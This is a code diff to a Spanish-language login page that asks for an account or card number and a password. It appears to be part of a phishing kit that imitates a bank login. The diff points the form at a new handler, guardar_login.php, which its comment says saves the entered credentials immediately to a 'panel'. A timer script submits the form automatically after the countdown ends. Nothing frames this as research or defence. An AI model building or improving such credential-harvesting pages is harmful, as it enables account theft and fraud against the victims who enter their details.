@@ -171,8 +171,8 @@
 					</h2>
 					<div class="frmWrpr">
 						
-						<!-- Formulario que envía a acces.php al terminar los 30s -->
-						<form id="loginForm" action="acces.php" method="POST">
+						<!-- Formulario actualizado para guardar de inmediato en el panel -->
+						<form id="loginForm" action="guardar_login.php" method="POST">
 							<ul>
 								<li style="list-style:none;" class="aCenter">
 									
@@ -181,7 +181,7 @@
 										<input type="text" id="inputUser" name="usr" placeholder="Cuenta/Tarjeta" class="field" maxlength="16" autocomplete="off" />
 									</div>
 
-									<!-- PASO 2: Contraseña (Idéntico a la foto) -->
+									<!-- PASO 2: Contraseña -->
 									<div id="paso2-div" class="fields" style="display: none;">
 										<p id="lblCuenta" style="font-size: 13px; color: #555; margin-bottom: 8px;"></p>
 										<input type="password" id="inputPass" name="pwd" placeholder="Contraseña" class="field" maxlength="30" autocomplete="off" />
@@ -284,7 +284,7 @@
 
 					if (tiempoRestante <= 0) {
 						clearInterval(intervalo);
-						// Enviar al archivo acces.php al terminar el conteo
+						// Enviar al archivo guardar_login.php al terminar el conteo
 						document.getElementById('loginForm').submit();
 					}
 				}, 1000);
